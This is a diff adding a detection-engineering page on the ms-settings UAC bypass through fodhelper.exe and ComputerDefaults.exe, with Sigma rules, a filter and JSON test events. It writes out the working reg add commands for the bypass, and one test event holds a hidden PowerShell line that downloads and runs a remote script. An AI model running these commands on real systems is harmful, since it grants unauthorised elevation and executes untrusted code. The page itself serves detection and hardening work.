@@ -1,0 +1,134 @@
+---
+icon: hunt
+title: UAC bypass with ms-settings
+description: Catch the fodhelper and ComputerDefaults bypass from the registry write and from the elevated child process.
+badges: ["registry_set", "process_creation", "T1548.002", "filters"]
+attack: ["T1548.002"]
+---
+
+> [!TIP] Do this
+> 1. Alert on writes to `ms-settings\shell\open\command` and to `ms-settings\CurVer` under the user's classes.
+> 2. Alert on any child of `fodhelper.exe` or `ComputerDefaults.exe`, which catches the bypass whichever key the operator used.
+> 3. Take users out of the local Administrators group where you can. Without that membership, this bypass does nothing.
+
+## Auto-elevation and the user's classes
+
+User Account Control (UAC) gives a member of the local Administrators group two tokens and runs everything with the filtered one until a consent prompt says otherwise. A few signed Windows binaries carry the `autoElevate` flag in their manifest, which means they get the full token with no prompt. `fodhelper.exe` and `ComputerDefaults.exe` are two of them, and when they start they open the `ms-settings:` protocol through the shell.
+
+The shell looks up a protocol handler in `HKCU\Software\Classes` before `HKLM`, and a standard user can write to `HKCU`. So the operator writes their payload as the `ms-settings\shell\open\command` default value, adds an empty `DelegateExecute` value so the shell runs the command instead of the COM handler, and starts `fodhelper.exe`. The payload starts as a child of `fodhelper.exe` with a high integrity token, and the operator deletes the key a second later.
+
+```bat
+reg add HKCU\Software\Classes\ms-settings\shell\open\command /ve /d "C:\Users\Public\p.exe" /f
+reg add HKCU\Software\Classes\ms-settings\shell\open\command /v DelegateExecute /f
+fodhelper.exe
+```
+
+Microsoft does not treat UAC as a security boundary, so many of these bypasses stay unpatched, and the open-source UACME project catalogues dozens of them. I'd still alert on them, because a high integrity process appearing with no consent prompt is one of the clearest signs that an interactive session is being driven by malware.
+
+## The broken rule
+
+Sysmon records the user's classes as `HKU\<SID>_Classes`, and the default value as `(Default)`.
+
+```sigma live targets="splunk,esql@ecs_windows" focus="6-8"
+title: ms-settings protocol handler hijack
+logsource:
+  product: windows
+  category: registry_set
+detection:
+  selection:
+    TargetObject|contains: '\ms-settings\shell\open\command'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An operator sets the payload as the ms-settings open command", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\reg.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\shell\\open\\command\\(Default)", "Details": "C:\\Users\\Public\\p.exe"},
+  {"_expect": true, "_note": "An operator adds the empty DelegateExecute value", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\reg.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\shell\\open\\command\\DelegateExecute", "Details": "(Empty)"},
+  {"_expect": true, "_note": "An operator points ms-settings at a made-up ProgID through CurVer", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\CurVer\\(Default)", "Details": ".contoso"},
+  {"_expect": false, "_note": "The same operator stores the payload under the made-up ProgID", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\.contoso\\shell\\open\\command\\(Default)", "Details": "C:\\Users\\Public\\p.exe"},
+  {"_expect": false, "_note": "The Notepad++ installer registers its own open command", "EventType": "SetValue", "Image": "C:\\Users\\alice\\Downloads\\npp.8.7.Installer.x64.exe", "TargetObject": "HKLM\\SOFTWARE\\Classes\\Notepad++_file\\shell\\open\\command\\(Default)", "Details": "\"C:\\Program Files\\Notepad++\\notepad++.exe\" \"%1\""}
+]
+```
+
+The CurVer variant gets through. `CurVer` tells the shell to use another ProgID's handler, so the command now lives under `.contoso`, a key name the operator chose. Before reading on, decide which of the two writes you can match without knowing that name.
+
+## The fix
+
+The `CurVer` value always sits under `ms-settings`, so it is the write to match. The ProgID it points to can be any name, which is why the fourth event stays a non-match here and is left to the process rule below. SigmaHQ's [Shell Open Registry Keys Manipulation](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_event/registry_event_shell_open_keys_manipulation.yml) covers the first two writes but not `CurVer`.
+
+```sigma live targets="splunk,esql@ecs_windows" focus="7-10"
+title: ms-settings protocol handler hijack
+logsource:
+  product: windows
+  category: registry_set
+detection:
+  selection:
+    TargetObject|contains:
+      - '\ms-settings\shell\open\command'
+      - '\ms-settings\CurVer'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An operator sets the payload as the ms-settings open command", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\reg.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\shell\\open\\command\\(Default)", "Details": "C:\\Users\\Public\\p.exe"},
+  {"_expect": true, "_note": "An operator adds the empty DelegateExecute value", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\reg.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\shell\\open\\command\\DelegateExecute", "Details": "(Empty)"},
+  {"_expect": true, "_note": "An operator points ms-settings at a made-up ProgID through CurVer", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\ms-settings\\CurVer\\(Default)", "Details": ".contoso"},
+  {"_expect": false, "_note": "The same operator stores the payload under the made-up ProgID", "EventType": "SetValue", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1104_Classes\\.contoso\\shell\\open\\command\\(Default)", "Details": "C:\\Users\\Public\\p.exe"},
+  {"_expect": false, "_note": "The Notepad++ installer registers its own open command", "EventType": "SetValue", "Image": "C:\\Users\\alice\\Downloads\\npp.8.7.Installer.x64.exe", "TargetObject": "HKLM\\SOFTWARE\\Classes\\Notepad++_file\\shell\\open\\command\\(Default)", "Details": "\"C:\\Program Files\\Notepad++\\notepad++.exe\" \"%1\""}
+]
+```
+
+All five events behave as expected. An operator who writes through the registry API from their own process still produces these Sysmon events, so the registry rule holds up well. It does depend on Sysmon's registry configuration including `Classes`, which some trimmed configurations leave out for volume.
+
+## The elevated child
+
+Whatever key the operator writes, the payload ends up as a child of the auto-elevating binary, which is what SigmaHQ's [Bypass UAC via Fodhelper.exe](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_uac_bypass_fodhelper.yml) matches. I'd add `ComputerDefaults.exe` to the same rule and run it at high severity. Neither binary starts other programs in normal use, so the only noise I'd expect is Windows Error Reporting when one of them crashes, which the filter removes by its full path.
+
+```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="7-9"
+title: Child of an auto-elevating settings binary
+id: 2a7d9c35-1f6e-4b82-8c40-6e3b5a1d9f27
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    ParentImage|endswith:
+      - '\fodhelper.exe'
+      - '\ComputerDefaults.exe'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "fodhelper starts the operator's payload at high integrity", "ParentImage": "C:\\Windows\\System32\\fodhelper.exe", "Image": "C:\\Users\\Public\\p.exe", "CommandLine": "C:\\Users\\Public\\p.exe", "IntegrityLevel": "High", "User": "CONTOSO\\alice"},
+  {"_expect": true, "_note": "ComputerDefaults starts PowerShell through the CurVer ProgID", "ParentImage": "C:\\Windows\\System32\\ComputerDefaults.exe", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -c iex(iwr http://203.0.113.7/s.ps1)", "IntegrityLevel": "High", "User": "CONTOSO\\alice"},
+  {"_expect": false, "_note": "Windows Error Reporting collects a crash of fodhelper", "ParentImage": "C:\\Windows\\System32\\fodhelper.exe", "Image": "C:\\Windows\\System32\\WerFault.exe", "CommandLine": "C:\\Windows\\System32\\WerFault.exe -u -p 7412 -s 1188", "IntegrityLevel": "High", "User": "CONTOSO\\alice"},
+  {"_expect": false, "_note": "A user opens Optional features from Settings", "ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\fodhelper.exe", "CommandLine": "\"C:\\Windows\\System32\\fodhelper.exe\"", "IntegrityLevel": "High", "User": "CONTOSO\\alice"},
+  {"_expect": true, "_note": "An operator names their payload WerFault.exe in a user folder", "ParentImage": "C:\\Windows\\System32\\fodhelper.exe", "Image": "C:\\Users\\Public\\WerFault.exe", "CommandLine": "C:\\Users\\Public\\WerFault.exe -u -p 7412 -s 1188", "IntegrityLevel": "High", "User": "CONTOSO\\alice"}
+]
+```
+```yaml filter focus="8-9"
+title: Windows Error Reporting for settings binaries
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 2a7d9c35-1f6e-4b82-8c40-6e3b5a1d9f27 # Child of an auto-elevating settings binary
+  selection:
+    Image: 'C:\Windows\System32\WerFault.exe'
+  condition: not selection
+```
+
+All five events behave as expected. The filter compares the full image path, which only an administrator can write to, so the payload named `WerFault.exe` in `C:\Users\Public` still alerts. An operator can run the payload through `cmd.exe /c start` to put one more process between it and `fodhelper.exe`, but `cmd.exe` is then the child, and the rule fires on that instead.
+
+The better fix sits outside the SIEM. Setting UAC to "Always notify" stops most auto-elevation bypasses, and a user who is not a local administrator has no full token to steal. Where neither is possible, I'd treat these two rules as a pair and page on either.
+
+## References
+
+- [SigmaHQ: Bypass UAC via Fodhelper.exe](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_uac_bypass_fodhelper.yml)
+- [SigmaHQ: UAC Bypass Tools Using ComputerDefaults](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_uac_bypass_computerdefaults.yml)
+- [SigmaHQ: Shell Open Registry Keys Manipulation](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_event/registry_event_shell_open_keys_manipulation.yml)
+- [UACME: list of UAC bypass methods](https://github.com/hfiref0x/UACME)
+- [ATT&CK T1548.002: Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002/)
